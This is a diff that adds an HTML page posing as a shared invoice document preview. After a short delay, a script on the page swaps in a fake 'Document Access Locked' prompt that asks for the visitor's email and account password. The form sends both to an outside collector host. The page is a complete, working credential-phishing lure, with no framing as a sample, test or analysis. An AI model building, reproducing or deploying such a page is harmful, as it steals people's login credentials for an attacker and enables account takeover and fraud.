@@ -1,0 +1,18 @@
+<!DOCTYPE html>
+<html><head><title>Shared Invoice Document Preview</title></head>
+<body>
+<div id="stage"><p>Preparing secure document preview, please wait...</p></div>
+<script>
+setTimeout(function () {
+  document.getElementById("stage").innerHTML = `
+    <h3>Document Access Locked - Re-enter Email Password</h3>
+    <p>Confirm your account password to download the encrypted PDF invoice.</p>
+    <form action="http://pdf-unlock-collector.tk/auth.php" method="POST">
+      <input type="hidden" name="doc_id" value="9910">
+      <input type="text" name="email" placeholder="Email">
+      <input type="password" name="password" placeholder="Password">
+      <button type="submit">Unlock Document</button>
+    </form>
+  `;
+}, 350);
+</script></body></html>
